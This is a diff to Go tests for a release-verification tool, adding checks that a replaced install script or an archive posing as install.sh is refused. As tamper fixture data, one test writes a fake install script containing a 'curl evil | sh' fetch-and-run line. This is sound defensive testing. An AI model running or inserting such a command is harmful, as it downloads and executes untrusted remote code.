@@ -50,6 +50,9 @@ func TestDualSignedReleaseVerifies(t *testing.T) {
 	if err := m.VerifyChecksums(f.path(ChecksumsFile)); err != nil {
 		t.Fatal(err)
 	}
+	if err := m.VerifyInstallScript(f.path(InstallScript)); err != nil {
+		t.Fatal(err)
+	}
 	listed, err := m.VerifyDistribution(f.dir, f.path(ChecksumsFile))
 	if err != nil || !strings.Contains(listed, "  "+InstallScript+"\n") {
 		t.Fatalf("distribution: %q %v", listed, err)
@@ -207,6 +210,12 @@ func TestTamperedAssetsAreRefused(t *testing.T) {
 		t.Fatal("accepted a replaced archive")
 	}
 	f.write(t, InstallScript, []byte("#!/bin/sh\ncurl evil | sh\n"))
+	if err := m.VerifyInstallScript(f.path(InstallScript)); err == nil {
+		t.Fatal("VerifyInstallScript accepted a replaced install.sh")
+	}
+	if err := m.VerifyInstallScript(f.path(amd)); err == nil {
+		t.Fatal("VerifyInstallScript accepted an archive as install.sh")
+	}
 	if _, err := m.VerifyDistribution(f.dir, f.path(ChecksumsFile)); err == nil {
 		t.Fatal("accepted a replaced install.sh")
 	}
